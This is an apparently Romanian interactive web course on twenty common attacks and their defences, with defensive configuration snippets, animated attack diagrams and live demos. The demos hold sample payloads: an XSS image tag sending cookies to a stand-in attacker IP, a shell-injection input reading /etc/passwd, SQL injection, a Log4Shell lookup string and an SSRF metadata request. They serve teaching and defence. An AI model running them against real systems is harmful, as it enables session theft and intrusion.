+<div class="card cfg"><h3>Comandă fără shell (Python) <button class="copy" data-c="c3">Copiază</button></h3>
+<pre id="c3">import ipaddress, subprocess
+
+ip = ipaddress.ip_address(host)  # aruncă ValueError dacă nu e IP
+subprocess.run(["ping", "-c", "1", str(ip)], check=True, timeout=5)</pre>
+<p>Capitolul 12. Validare strictă și argumente într-o listă: niciun shell nu interpretează ; sau |.</p></div>
+
+<div class="card cfg"><h3>Cookie de sesiune <button class="copy" data-c="c4">Copiază</button></h3>
+<pre id="c4">Set-Cookie: sid=…; Path=/; Secure; HttpOnly; SameSite=Lax</pre>
+<p>Capitolele 10, 11 și 15. Secure: doar prin HTTPS. HttpOnly: invizibil pentru JavaScript. SameSite: nu pleacă în cererile pornite de pe alt site.</p></div>
+
+<div class="card cfg"><h3>nginx: CSP, HSTS și limită la login <button class="copy" data-c="c5">Copiază</button></h3>
+<pre id="c5">limit_req_zone $binary_remote_addr zone=login:10m rate=5r/m;
+
+server {
+    add_header Content-Security-Policy "default-src 'self'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'" always;
+    add_header Strict-Transport-Security "max-age=31536000; includeSubDomains" always;
+
+    location /login {
+        limit_req zone=login burst=5;
+        proxy_pass http://app;
+    }
+}</pre>
+<p>Capitolele 4, 5 și 10. CSP fără 'unsafe-inline' blochează scripturile strecurate în pagină, HSTS ține browserul pe HTTPS, iar limita încetinește încercările de parole de la aceeași adresă.</p></div>
+
+<div class="card cfg"><h3>AWS: IMDSv2 obligatoriu <button class="copy" data-c="c6">Copiază</button></h3>
+<pre id="c6">aws ec2 modify-instance-metadata-options \
+    --instance-id i-0123456789abcdef0 \
+    --http-tokens required \
+    --http-put-response-hop-limit 1</pre>
+<p>Capitolul 16. Fără token obținut prin PUT, serviciul de metadate nu mai răspunde, deci un SSRF obișnuit nu primește chei.</p></div>
+</section>
+
+<section class="ch" id="recap">
+<p class="num">RECAPITULARE</p>
+<h2>Douăzeci de atacuri, trei idei</h2>
+<p>Capitolele se grupează după ce atacă:</p>
+<div class="grp"><b>Oamenii</b><span>Atacurile care păcălesc o persoană, nu o mașină.</span><div class="toc"><a href="#phish">1 · Phishing</a><a href="#pass">4 · Parole</a></div></div><div class="grp"><b>Malware</b><span>Cod rău care ajunge pe un calculator și lucrează pentru atacator.</span><div class="toc"><a href="#mal">2 · Malware</a><a href="#ransom">3 · Ransomware</a></div></div><div class="grp"><b>Rețeaua</b><span>Atacuri asupra drumului pe care merg pachetele.</span><div class="toc"><a href="#mitm">5 · MitM / ARP</a><a href="#wifi">6 · Evil twin</a><a href="#dns">7 · DNS spoofing</a><a href="#ddos">8 · DDoS</a></div></div><div class="grp"><b>Aplicațiile web</b><span>Atacuri prin cererile trimise unui site.</span><div class="toc"><a href="#sqli">9 · SQL injection</a><a href="#xss">10 · XSS</a><a href="#csrf">11 · CSRF</a><a href="#cmd">12 · Command injection</a><a href="#idor">14 · Access control</a><a href="#sess">15 · Sesiuni</a><a href="#ssrf">16 · SSRF</a></div></div><div class="grp"><b>Cod, sistem și proces</b><span>Bug-uri de memorie, dependențe, patch-uri, drepturi și configurări.</span><div class="toc"><a href="#bof">13 · Buffer overflow</a><a href="#misc">17 · Configurare</a><a href="#supply">18 · Supply chain</a><a href="#zday">19 · Zero-day</a><a href="#priv">20 · Escaladare</a></div></div>
+<p>Și se leagă într-un lanț. La Pâinea Bunicii, phishing-ul (1) a livrat un troian (2), troianul a urcat la SYSTEM și a folosit un hash de administrator (20), iar finalul a fost ransomware (3). Fiecare verigă putea fi ruptă: o cheie FIDO2, extensiile vizibile, un cont de admin care nu se loghează pe stații, un backup offline.</p>
+<div class="card"><h3>Trei idei care se repetă</h3><ul>
+<li><b>Nu amesteca datele cu codul.</b> SQL injection, XSS, command injection, buffer overflow și Log4Shell sunt aceeași greșeală: text venit din afară e tratat ca instrucțiune.</li>
+<li><b>Verifică pe server, la fiecare cerere.</b> CSRF, IDOR, sesiunile furate și SSRF reușesc când serverul presupune că o cerere e legitimă pentru că vine cu un cookie sau din interior.</li>
+<li><b>Presupune că un strat cade.</b> Zero-day-urile, ransomware-ul și mișcarea laterală se opresc doar prin straturi: privilegii minime, segmentare, backup offline, detecție.</li>
+</ul></div>
+</section>
+
+<button id="quiz">Exersează în Quiz</button>
+
+<h3>Surse</h3>
+<ol class="src">
+<li><a href="https://owasp.org/Top10/">OWASP Top 10 (2021)</a></li>
+<li><a href="https://attack.mitre.org/">MITRE ATT&amp;CK</a></li>
+<li><a href="https://pages.nist.gov/800-63-3/sp800-63b.html">NIST SP 800-63B – Digital Identity Guidelines</a></li>
+<li><a href="https://www.cisa.gov/news-events/alerts/2014/01/17/udp-based-amplification-attacks">CISA – UDP-Based Amplification Attacks (TA14-017A)</a></li>
+<li><a href="https://www.lockheedmartin.com/en-us/capabilities/cyber/cyber-kill-chain.html">Lockheed Martin – Cyber Kill Chain</a></li>
+</ol>
+</main>
+
+<script>
+{
+const D = document, $ = (s, r = D) => r.querySelector(s), $$ = (s, r = D) => [...r.querySelectorAll(s)];
+const MOTION = D.documentElement.dataset.motion || 'full', FULL = MOTION === 'full';
+const NS = 'http://www.w3.org/2000/svg';
+const el = (t, a, p) => { const e = D.createElementNS(NS, t); for (const k in a) e.setAttribute(k, a[k]); if (p) p.append(e); return e; };
+const esc = s => s.replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+const num = (x, d = 0) => x.toLocaleString('ro-RO', { maximumFractionDigits: d });
+const onResize = (node, fn) => { let w = 0; new ResizeObserver(() => { const W = Math.round(node.clientWidth); if (W && W !== w) { w = W; fn(W); } }).observe(node); };
+const sw = (box, fn) => { const bs = $$('button', box); const pick = b => { bs.forEach(x => x.setAttribute('aria-pressed', String(x === b))); fn(b.dataset.v); }; bs.forEach(b => b.addEventListener('click', () => pick(b))); pick(bs.find(b => b.getAttribute('aria-pressed') === 'true') || bs[0]); };
+const toggle = (b, fn) => b.addEventListener('click', () => { b.setAttribute('aria-pressed', String(b.getAttribute('aria-pressed') !== 'true')); fn(b.getAttribute('aria-pressed') === 'true'); });
+
+/* ---------- scheme animate ---------- */
+const FLOWS = {"main": {"h": 300, "nodes": {"m": [0.5, 0, "Mallory", "atk"], "si": [0, 0.45, "Site"], "i": [1, 0.45, "PC Ioana"], "dc": [0, 1, "DC"], "fs": [1, 1, "Fișiere"]}, "steps": [["m", "si", "recunoaștere", "1 · Recunoaștere: Mallory citește site-ul brutăriei și LinkedIn. Află că Ioana plătește furnizorii, printre ei Morarul SRL.", "b"], ["m", "i", "factura.pdf", "2 · Livrare: e-mailul „Factură restantă” cu atașamentul factura.pdf.exe (capitolele 1 și 2).", "b"], ["i", "m", "beacon", "3 · Exploatare și instalare: Ioana deschide fișierul, troianul se instalează și „sună acasă”: comandă și control.", "bs"], ["i", "dc", "pass-the-hash", "4 · Escaladare și mișcare laterală: hash-ul unui administrator, folosit pe controlerul de domeniu (capitolul 20).", "bx"], ["fs", "m", "date", "5 · Exfiltrare: facturile și datele angajaților pleacă la Mallory (capitolul 3).", "bs"], ["dc", "fs", "criptare", "6 · Acțiuni asupra obiectivului: serverul de fișiere e criptat, iar pe ecrane apare nota de răscumpărare.", "bx"]]}, "phish": {"h": 230, "nodes": {"m": [0.5, 0, "Mallory", "atk"], "i": [0, 1, "Ioana"], "f": [0.5, 1, "Site fals", "atk"], "b": [1, 1, "Banca"]}, "steps": [["m", "i", "e-mail", "Mallory trimite e-mailul „Factură restantă – Morarul SRL”, cu un link spre o adresă care seamănă cu a băncii.", "b"], ["i", "f", "parolă+cod", "Ioana deschide linkul. Pagina arată ca a băncii; ea tastează parola și codul primit prin SMS.", ""], ["f", "b", "parolă+cod", "Pagina falsă trimite imediat parola și codul la banca reală. Login reușit.", "b"], ["b", "f", "sesiune", "Banca dă cookie-ul de sesiune paginii false, crezând că vorbește cu Ioana.", "b"], ["f", "m", "sesiune", "Mallory primește sesiunea deja autentificată. Codul SMS nu l-a oprit.", "b"]]}, "mal": {"h": 230, "nodes": {"m": [0.5, 0, "Mallory", "atk"], "i": [0, 0.5, "PC Ioana"], "r": [1, 0.5, "PC Radu"], "c": [0.5, 1, "Casa"]}, "steps": [["m", "i", "factura.pdf", "Troian: Ioana deschide „factura.pdf”, de fapt factura.pdf.exe. Programul se instalează cu acordul ei.", "bx"], ["i", "m", "beacon", "Troianul „sună acasă” la serverul de comandă și control. Mallory are o ușă în rețea.", "b"], ["i", "r", "vierme", "Vierme: codul se copiază singur pe PC-ul lui Radu, printr-un serviciu de rețea nepatch-uit. Nimeni nu dă clic.", "bx"], ["r", "c", "vierme", "Și de acolo pe casa de marcat. Răspândirea nu mai depinde de oameni.", "bx"]]}, "ransom": {"h": 250, "nodes": {"m": [0.5, 0, "Mallory", "atk"], "p": [0.5, 0.45, "PC Ioana"], "fs": [0, 1, "Fișiere"], "bk": [0.5, 1, "Backup"], "of": [1, 1, "Offline", "off"]}, "steps": [["m", "p", "comandă", "Mallory, deja în rețea, pornește atacul de pe PC-ul Ioanei.", "bx"], ["p", "m", "date", "Exfiltrare: facturile și datele angajaților pleacă la Mallory. Asta e pârghia pentru a doua amenințare.", "b"], ["p", "fs", "criptare", "Serverul de fișiere e criptat. Pe ecrane apare nota de răscumpărare.", "bx"], ["p", "bk", "criptare", "Discul de backup, conectat permanent, e criptat și el.", "bx"], ["of", "of", "intact", "Copia offline nu poate fi atinsă: nu e conectată la nimic. Din ea se restaurează.", ""]]}, "pass": {"h": 230, "nodes": {"fo": [0, 0, "Forum"], "m": [0.5, 1, "Mallory", "atk"], "s": [1, 0, "Magazin"]}, "steps": [["fo", "m", "listă", "O breșă veche: lista cu e-mailuri și parole a forumului ajunge la Mallory.", "b"], ["m", "s", "1 mil. perechi", "Credential stuffing: un script încearcă fiecare pereche pe magazin, din mii de IP-uri.", "b"], ["s", "m", "eșec", "Aproape toate încercările eșuează. Nu contează.", ""], ["m", "s", "ioana:Paine…", "Perechea Ioanei se potrivește: a refolosit parola.", "bx"], ["s", "m", "acces", "Contul Ioanei e al lui Mallory. Nicio parolă n-a fost „spartă”.", "b"]]}, "mitm": {"h": 230, "nodes": {"i": [0, 1, "PC Ioana"], "r": [1, 1, "Router"], "m": [0.5, 0, "Mallory", "atk"]}, "steps": [["m", "i", "ARP .1", "„192.168.1.1 e la MAC-ul meu”: tabela ARP a PC-ului e otrăvită.", "bx"], ["m", "r", "ARP .23", "„192.168.1.23 e la MAC-ul meu”: la fel și tabela routerului.", "bx"], ["i", "m", "trafic", "PC-ul Ioanei trimite totul spre „router”, adică spre Mallory.", ""], ["m", "r", "retrimis", "Mallory citește sau modifică, apoi retrimite. Conexiunea merge, deci nimeni nu bănuiește.", "b"], ["r", "m", "răspuns", "Și răspunsurile trec pe la el. Rămâne de necitit doar traficul TLS.", ""]]}, "wifi": {"h": 250, "nodes": {"rd": [0, 0.5, "Radu"], "ap": [0.55, 0, "AP real"], "tw": [0.55, 1, "AP fals", "atk"], "net": [1, 0.5, "Internet"]}, "steps": [["tw", "rd", "deauth", "Cadre de deautentificare care par trimise de AP-ul real: Radu e deconectat.", "b"], ["rd", "tw", "asociere", "Telefonul caută din nou „Cafenea_Centru” și alege semnalul cel mai puternic: AP-ul fals.", ""], ["rd", "tw", "trafic", "Tot traficul lui Radu trece acum prin laptopul lui Mallory, care poate servi pagini sau DNS falsificate.", "bs"], ["tw", "net", "retrimis", "AP-ul fals trimite totul mai departe prin 4G. Internetul merge, Radu nu observă nimic.", ""]]}, "dns": {"h": 250, "nodes": {"i": [0, 0, "PC Ioana"], "rs": [0.5, 0.5, "Resolver"], "ns": [1, 0, "DNS bancă"], "m": [1, 1, "Mallory", "atk"]}, "steps": [["i", "rs", "banca.example?", "Ioana tastează adresa corectă. PC-ul întreabă resolver-ul.", ""], ["rs", "ns", "ID 4711", "Resolver-ul întreabă serverul autoritar al băncii, cu ID-ul 4711.", ""], ["m", "rs", "×1000 false", "Mallory trimite mii de răspunsuri cu ID-uri diferite. Unul are 4711 și ajunge primul.", "bx"], ["ns", "rs", "răspuns real", "Răspunsul real vine prea târziu și e ignorat.", ""], ["rs", "i", "198.51.100.66", "Resolver-ul dă adresa lui Mallory și o ține în cache pentru toată firma.", "b"]]}, "ddos": {"h": 250, "nodes": {"m": [0, 0, "Mallory", "atk"], "bt": [0, 1, "Botnet", "atk"], "rf": [0.5, 0.5, "memcached"], "s": [1, 0.5, "Magazin"]}, "steps": [["m", "bt", "comandă", "Mallory dă comanda botnet-ului: mii de camere și routere cu parole implicite.", "b"], ["bt", "rf", "15 B src=.10", "Fiecare bot trimite cereri de câțiva octeți către servere memcached expuse, cu sursa falsificată: IP-ul magazinului.", "b"], ["rf", "s", "×50.000", "Serverele răspund la IP-ul din pachet, cu răspunsuri uriașe. Magazinul primește trafic pe care nu l-a cerut.", "bx"], ["s", "s", "offline", "Legătura e plină. Clienții reali nu mai pot comanda.", "b"]]}, "sqli": {"h": 230, "nodes": {"m": [0, 0, "Mallory", "atk"], "s": [0.5, 0.5, "Magazin"], "db": [1, 1, "Baza date"]}, "steps": [["m", "s", "admin' --", "Mallory scrie admin' -- în câmpul de utilizator.", "b"], ["s", "db", "SELECT…", "Aplicația lipește textul în interogare. Tot ce urmează după -- devine comentariu, inclusiv verificarea parolei.", "bx"], ["db", "s", "rândul admin", "Baza de date execută exact ce a primit și întoarce contul admin.", ""], ["s", "m", "sesiune admin", "Mallory e logat ca administrator al magazinului.", "b"]]}, "xss": {"h": 230, "nodes": {"m": [0, 0, "Mallory", "atk"], "s": [0.5, 0.5, "Magazin"], "rd": [1, 1, "Radu"]}, "steps": [["m", "s", "recenzie", "Mallory postează o recenzie care conține HTML cu JavaScript.", "b"], ["s", "rd", "pagină+script", "Magazinul o salvează și o afișează cu innerHTML. Radu deschide pagina de moderare.", "bx"], ["rd", "m", "date sesiune", "Scriptul rulează în browserul lui Radu ca parte din site și trimite datele la Mallory.", "b"]]}, "csrf": {"h": 230, "nodes": {"i": [0.5, 0, "Ioana"], "ev": [0, 1, "Site rău", "atk"], "bk": [1, 1, "Banca"]}, "steps": [["i", "bk", "login", "Ioana se loghează la bancă. Cookie-ul de sesiune rămâne în browser.", ""], ["i", "ev", "vizită", "În alt tab, deschide „Rețete de Paște”, pagina lui Mallory.", ""], ["ev", "i", "formular ascuns", "Pagina conține un formular invizibil, trimis automat de JavaScript.", "b"], ["i", "bk", "POST+cookie", "Browserul trimite cererea de transfer și atașează singur cookie-ul băncii. Transferul se execută.", "bx"]]}, "cmd": {"h": 230, "nodes": {"m": [0, 0, "Mallory", "atk"], "s": [0.5, 0.5, "Magazin"], "sh": [1, 1, "Shell"]}, "steps": [["m", "s", "7; cat …", "Mallory scrie în câmpul de adresă: 192.0.2.7; cat /etc/passwd", "b"], ["s", "sh", "ping …; cat …", "Aplicația lipește textul în comandă și o dă shell-ului.", "b"], ["sh", "sh", "2 comenzi", "Shell-ul vede ; și rulează două comenzi: ping, apoi cat.", "bx"], ["sh", "s", "output", "Rezultatul ambelor comenzi se întoarce în aplicație.", ""], ["s", "m", "/etc/passwd", "Lista conturilor apare în pagină. Pasul următor ar fi descărcarea unui troian.", "b"]]}, "idor": {"h": 230, "nodes": {"m": [0, 0, "Mallory", "atk"], "s": [0.5, 0.5, "Magazin"], "db": [1, 1, "Baza date"]}, "steps": [["m", "s", "GET /1043", "Mallory, logat cu propriul cont, cere /facturi/1043 în loc de 1044.", "b"], ["s", "db", "id=1043", "Serverul verifică doar că e logat și caută factura după id.", ""], ["db", "s", "factura 1043", "Baza de date întoarce factura Hotelului Central.", ""], ["s", "m", "factura altuia", "Mallory o primește. Un script de zece linii le descarcă pe toate.", "b"]]}, "sess": {"h": 230, "nodes": {"rd": [0, 1, "Radu"], "s": [1, 1, "Magazin"], "m": [0.5, 0, "Mallory", "atk"]}, "steps": [["rd", "s", "sid=8f3a…", "Radu, pe Wi-Fi deschis, intră în panou prin http://. Cookie-ul sid pleacă în clar.", ""], ["rd", "m", "copie", "Pe aceeași rețea, Mallory capturează pachetul și citește sid-ul.", "b"], ["m", "s", "sid=8f3a…", "Mallory trimite cererile lui cu sid-ul lui Radu.", "b"], ["s", "m", "panou admin", "Serverul vede un sid valid: pentru el, Mallory e Radu. Parola și MFA n-au contat.", "bx"]]}, "ssrf": {"h": 250, "nodes": {"m": [0, 0, "Mallory", "atk"], "s": [0.5, 0.5, "Magazin"], "md": [0, 1, "Metadate"], "st": [1, 1, "Stocare"]}, "steps": [["m", "s", "url=169.254…", "Mallory cere „poza” de la adresa serviciului de metadate.", "b"], ["s", "md", "GET", "Serverul face cererea din interiorul cloud-ului. Din afară, adresa nu e accesibilă.", "b"], ["md", "s", "chei temporare", "Serviciul de metadate (IMDSv1) răspunde cu credențialele rolului mașinii.", ""], ["s", "m", "chei", "Magazinul afișează „poza”: textul cu cheile.", "b"], ["m", "st", "cu cheile", "Mallory folosește cheile direct pe stocarea din cloud și descarcă backup-urile.", "bx"]]}, "misc": {"h": 230, "nodes": {"m": [0.5, 0, "Mallory", "atk"], "cam": [0, 1, "Cameră"], "bu": [1, 1, "Stocare"]}, "steps": [["m", "cam", "scan :80", "Un scanner găsește panoul de administrare al camerei, expus pe internet.", "b"], ["m", "cam", "admin/admin", "Parola implicită merge din prima.", "bx"], ["m", "bu", "listare", "Spațiul de stocare permite listarea anonimă.", "bx"], ["bu", "m", "backup.sql", "backup.sql, cu toți clienții, se descarcă fără niciun exploit.", "b"]]}, "supply": {"h": 230, "nodes": {"m": [0, 0, "Mallory", "atk"], "s": [0.5, 0.5, "Magazin"], "l": [1, 1, "LDAP rău", "atk"]}, "steps": [["m", "s", "${jndi:…}", "O cerere obișnuită, cu un User-Agent special.", "b"], ["s", "s", "log.info(…)", "Aplicația scrie User-Agent-ul în log. Log4j vede ${jndi:…} și îl interpretează.", ""], ["s", "l", "lookup", "Serverul magazinului contactează singur serverul LDAP al lui Mallory.", ""], ["l", "s", "clasă Java", "Răspunsul indică o clasă Java pe care magazinul o descarcă și o execută.", "bx"], ["s", "m", "shell", "Mallory poate rula cod pe server. Scor CVSS: 10.", "b"]]}, "zday": {"h": 250, "nodes": {"m": [0.5, 0, "Mallory", "atk"], "pb": [0, 1, "Brutăria"], "pr": [0.5, 0.55, "Furnizor"], "ps": [1, 1, "Patiseria"]}, "steps": [["m", "pb", "0-day", "Ziua 0: exploit pentru o vulnerabilitate necunoscută. Nu există patch, iar antivirusul nu are semnătură.", "bx"], ["pb", "pr", "raport", "Radu descoperă intruziunea și o raportează furnizorului.", ""], ["pr", "pb", "patch", "Furnizorul publică patch-ul. Brutăria îl instalează în aceeași zi.", "f"], ["pr", "ps", "patch", "Patiseria primește și ea patch-ul, dar îl amână.", ""], ["m", "ps", "n-day", "O săptămână mai târziu, un exploit public lovește Patiseria, încă nepatch-uită.", "bx"]]}, "priv": {"h": 250, "nodes": {"i": [0, 0, "PC Ioana"], "dc": [1, 0, "DC"], "fs": [1, 1, "Fișiere"], "m": [0, 1, "Mallory", "atk"]}, "steps": [["m", "i", "troian", "Punctul de plecare: troianul din capitolul 2, cu drepturile Ioanei.", "bx"], ["i", "i", "SYSTEM", "Escaladare locală: un serviciu vechi care rulează ca SYSTEM are un bug. Troianul devine SYSTEM.", "b"], ["i", "i", "hash admin", "Ca SYSTEM, citește memoria și găsește hash-ul NTLM al contului de administrator al lui Radu.", "b"], ["i", "dc", "pass-the-hash", "Folosește hash-ul direct pe controlerul de domeniu. Nu trebuie să spargă nimic.", "bx"], ["dc", "fs", "admin peste tot", "De pe DC are drepturi pe orice mașină. Serverul de fișiere e al lui; de aici, capitolul 3.", "bx"]]}};
+const MOVE = 1100, HOLD = 2000;
+const ease = t => t < .5 ? 2 * t * t : 1 - (2 - 2 * t) ** 2 / 2;
+const flows = []; let raf = 0, last = 0;
+const tick = now => { const dt = Math.min(64, now - last); last = now; let any = false; for (const f of flows) if (f(dt)) any = true; raf = any ? requestAnimationFrame(tick) : 0; };
+const kick = () => { if (!raf) { last = performance.now(); raf = requestAnimationFrame(tick); } };
+
+$$('[data-flow]').forEach(box => {
+  const spec = FLOWS[box.dataset.flow], n = spec.steps.length, svg = $('svg', box), ol = $('ol', box), leg = $('.legend', box);
+  const [bP, bN, bR] = $$('.ctl button', box);
+  let i = MOTION === 'off' ? n - 1 : 0, t = FULL ? 0 : MOVE, playing = FULL, vis = false, W = 0, N = {}, pk = null, pr, pt, pw = 0, shown = '';
+  if (ol) spec.steps.forEach(s => { const li = D.createElement('li'); li.textContent = s[3]; ol.append(li); });
+  const lis = ol ? [...ol.children] : [];
+  const draw = w => {
+    W = w; const H = spec.h; svg.replaceChildren(); svg.setAttribute('viewBox', `0 0 ${W} ${H}`); svg.setAttribute('height', H);
+    const bw = Math.round(Math.max(84, Math.min(128, W * .27))), bh = 40;
+    const P = k => { const v = spec.nodes[k]; return [bw / 2 + 2 + v[0] * (W - bw - 4), bh / 2 + 2 + v[1] * (H - bh - 4)]; };
+    const seen = new Set();
+    for (const s of spec.steps) {
+      if (s[0] === s[1]) continue;
+      const key = [s[0], s[1]].sort().join(); if (seen.has(key)) continue; seen.add(key);
+      const a = P(s[0]), b = P(s[1]); el('line', { x1: a[0], y1: a[1], x2: b[0], y2: b[1], class: 'lk' }, svg);
+    }
+    N = {};
+    for (const k in spec.nodes) {
+      const v = spec.nodes[k], [x, y] = P(k), g = el('g', { transform: `translate(${x} ${y})` }, svg);
+      const r = el('rect', { x: -bw / 2, y: -bh / 2, width: bw, height: bh, rx: 8, class: 'nb ' + (v[3] || '') }, g);
+      el('text', { 'text-anchor': 'middle', y: 5 }, g).textContent = v[2];
+      N[k] = { x, y: y < H / 2 ? y + 38 : y - 38, r };  // pachetul stă lângă nod, nu peste eticheta lui
+    }
+    pk = el('g', { class: 'pk' }, svg); pr = el('rect', { y: -14, height: 28, rx: 7 }, pk); pt = el('text', { 'text-anchor': 'middle', y: 5 }, pk);
+    shown = ''; render();
+  };
+  const render = () => {
+    if (!pk) return;
+    const s = spec.steps[i], p = FULL ? ease(Math.min(1, t / MOVE)) : 1, a = N[s[0]], b = N[s[1]], key = i + ':' + (p >= 1);
+    if (key !== shown) {
+      shown = key;
+      pt.textContent = s[2]; pw = s[2].length * 8.6 + 18; pr.setAttribute('width', pw); pr.setAttribute('x', -pw / 2);
+      pk.setAttribute('class', 'pk' + (s[4].includes('b') ? ' bad' : ''));
+      const own = new Set();
+      for (let j = 0; j <= i && !(j === i && p < 1); j++) {
+        const [f, to, , , fl] = spec.steps[j];
+        if (fl.includes('x')) own.add(to); if (fl.includes('s')) own.add(f); if (fl.includes('f')) own.delete(to);
+      }
+      for (const k in N) N[k].r.classList.toggle('own', own.has(k));
+      lis.forEach((li, j) => { li.className = j === i ? 'cur' : j < i ? 'past' : ''; });
+      if (leg) leg.textContent = s[3];
+    }
+    const x = Math.max(pw / 2, Math.min(W - pw / 2, a.x + (b.x - a.x) * p)), y = a.y + (b.y - a.y) * p;
+    pk.setAttribute('transform', `translate(${x.toFixed(1)} ${y.toFixed(1)})`);
+  };
+  const setP = v => { playing = v; bP.textContent = v ? 'Pauză' : 'Redă'; if (v) kick(); };
+  if (!FULL) bP.hidden = true;
+  bP.addEventListener('click', () => setP(!playing));
+  bN.addEventListener('click', () => { i = (i + 1) % n; t = FULL ? 0 : MOVE; setP(false); render(); kick(); });
+  bR.addEventListener('click', () => { i = 0; t = FULL ? 0 : MOVE; render(); if (FULL) setP(true); });
+  flows.push(dt => {
+    if (!vis || !pk || !(playing || t < MOVE)) return false;
+    t += dt; if (playing && t >= MOVE + HOLD) { i = (i + 1) % n; t = 0; }
+    render(); return true;
+  });
+  new IntersectionObserver(es => { vis = es[0].isIntersecting; if (vis) kick(); }).observe(box);
+  onResize($('.fw', box), draw);
+});
+
+/* ---------- parole ---------- */
+{
+  const L = $('#pw-len'), out = $('#pw-out'); let cs = 62, sp = 1e11;
+  const SP = { 1e11: 'offline, cu MD5 pe un GPU (~10<sup>11</sup>/s)', 1000: 'offline, cu bcrypt cost 12 (~10<sup>3</sup>/s)', 0.0833: 'online, cu 5 încercări pe minut' };
+  const pow = x => { const e = Math.floor(Math.log10(x)); return e < 6 ? num(x) : `${num(x / 10 ** e, 1)} × 10<sup>${e}</sup>`; };
+  const dur = s => s < 1 ? 'sub o secundă' : s < 120 ? `${num(s)} secunde` : s < 7200 ? `${num(s / 60)} minute` : s < 172800 ? `${num(s / 3600)} ore` : s < 63e6 ? `${num(s / 86400)} zile` : s < 3.15e13 ? `${num(s / 3.156e7)} ani` : 'peste un milion de ani';
+  const go = () => {
+    const len = Math.round(+L.value);
+    if (!(len >= 4 && len <= 24)) { out.textContent = 'Alege o lungime între 4 și 24.'; return; }
+    const total = cs ** len;
+    out.innerHTML = `${cs}<sup>${len}</sup> ≈ ${pow(total)} combinații. ${SP[sp]}, în medie: <b>${dur(total / 2 / sp)}</b>.` +
+      (sp < 1 ? ' Online, limitarea face chiar și o parolă scurtă greu de ghicit; de aceea atacatorii vor baza de date, ca să atace offline.' : sp < 1e4 ? ' Același hash furat, dar fiecare încercare costă de 100 de milioane de ori mai mult decât la MD5.' : ' Un hash rapid, fără nimic care să încetinească: aici contează doar lungimea.');
+  };
+  sw($('#pw-cs'), v => { cs = +v; go(); }); sw($('#pw-sp'), v => { sp = +v; go(); });
+  L.addEventListener('input', go);
+}
+
+/* ---------- amplificare ---------- */
+{
+  const up = $('#amp-up'), out = $('#amp-out'); let f = 54;
+  const WHY = { 54: 'DNS: o întrebare scurtă despre un domeniu cu multe înregistrări aduce un răspuns lung.', 30.8: 'SSDP: dispozitivele UPnP din case răspund cu descrieri lungi la o cerere de descoperire.', 556.9: 'NTP: comanda veche monlist întorcea lista ultimilor 600 de clienți ai serverului.', 51000: 'memcached: atacatorul pune întâi o valoare mare în cache, apoi o cere de mii de ori, cu sursa victimei.' };
+  const bw = m => m >= 1e6 ? `${num(m / 1e6, 2)} Tbps` : m >= 1e3 ? `${num(m / 1e3, 1)} Gbps` : `${num(m)} Mbps`;
+  const go = () => {
+    const v = Math.round(+up.value);
+    if (!(v >= 1 && v <= 10000)) { out.textContent = 'Alege o bandă între 1 și 10.000 Mbps.'; return; }
+    out.innerHTML = `Mallory trimite ${bw(v)}. Magazinul primește până la <b>${bw(v * f)}</b>, de ${num(f, 1)} ori mai mult. ${WHY[f]}`;
+  };
+  sw($('#amp-p'), v => { f = +v; go(); }); up.addEventListener('input', go);
+}
+
+/* ---------- SQL injection ---------- */
+{
+  const nm = $('#sq-n'), q = $('#sq-q'), v = $('#sq-v'); let mode = 'concat';
+  const go = () => {
+    const n = nm.value, quote = n.includes("'");
+    if (mode === 'concat') {
+      q.innerHTML = `SELECT id FROM users WHERE name = '<mark>${esc(n)}</mark>' AND pass_hash = '9f2c…e1'`;
+      v.innerHTML = !quote ? `Interogare normală: textul rămâne între ghilimele și se caută utilizatorul „${esc(n)}”.`
+        : /;/.test(n) ? 'După <b>;</b> începe a doua comandă: <b>DROP TABLE comenzi</b>. Dacă driverul acceptă mai multe instrucțiuni într-un apel, comenzile magazinului dispar.'
+        : /or\s+'?1'?\s*=\s*'?1/i.test(n) ? `Condiția devine <b>name = '' OR '1'='1'</b>: adevărată pentru toate rândurile${/--/.test(n) ? ', iar -- taie verificarea parolei' : ''}. Aplicația îl loghează pe primul utilizator găsit, de obicei adminul.`
+        : /--|#/.test(n) ? 'Ghilimeaua închide șirul, iar <b>--</b> transformă restul în comentariu. Verificarea parolei dispare: login fără parolă.'
+        : 'Ghilimeaua rupe interogarea: eroare de sintaxă. Mesajul de eroare îi spune lui Mallory că poate injecta.';
+    } else {
+      q.innerHTML = `SELECT id FROM users WHERE name = $1 AND pass_hash = $2\n-- $1 = <mark>${esc(JSON.stringify(n))}</mark>\n-- $2 = "9f2c…e1"`;
+      v.innerHTML = quote ? `Valoarea pleacă separat de comandă. Baza de date caută un utilizator al cărui nume e, literal, „${esc(n)}”. Nu există, deci <b>login refuzat</b>.` : 'Interogare normală. Valoarea pleacă separat de comandă și nu poate deveni niciodată SQL.';
+    }
+  };
+  $$('#sq-pre button').forEach(b => b.addEventListener('click', () => { nm.value = b.dataset.v; go(); }));
+  sw($('#sq-m'), m => { mode = m; go(); }); nm.addEventListener('input', go);
+}
+
+/* ---------- XSS ---------- */
+{
+  const inp = $('#xs-in'), q = $('#xs-q'), v = $('#xs-v'); let mode = 'raw';
+  inp.value = `Pâine excelentă! <img src=x onerror="new Image().src='//198.51.100.66/?c='+document.cookie">`;
+  const go = () => {
+    const c = inp.value, out = mode === 'raw' ? c : esc(c);
+    q.textContent = `<div class="recenzie">${out}</div>`;
+    v.innerHTML = mode === 'esc' ? (/[<>&"']/.test(c) ? 'Caracterele speciale devin entități: <code>&amp;lt;</code> în loc de <code>&lt;</code>. Browserul afișează textul exact cum a fost scris și <b>nu creează niciun element</b>. Nimic nu rulează.' : 'Text simplu, afișat ca text.')
+      : /<\s*script|\son[a-z]+\s*=|javascript:/i.test(c) ? 'Browserul interpretează recenzia ca HTML. Creează elementul, imaginea „x” nu se încarcă, iar <b>onerror rulează codul lui Mallory</b> cu drepturile magazinului.'
+      : /</.test(c) ? 'Etichetele sunt interpretate ca HTML. De data asta nu rulează nimic, dar ușa e deschisă.' : 'Text simplu: nu e nimic de interpretat. Problema apare la primul &lt;.';
+  };
+  sw($('#xs-m'), m => { mode = m; go(); }); inp.addEventListener('input', go);
+}
+
+/* ---------- stiva ---------- */
+{
+  const inp = $('#st-in'), grid = $('#st-grid'), v = $('#st-v'); let can = false, timer = 0, cells = [];
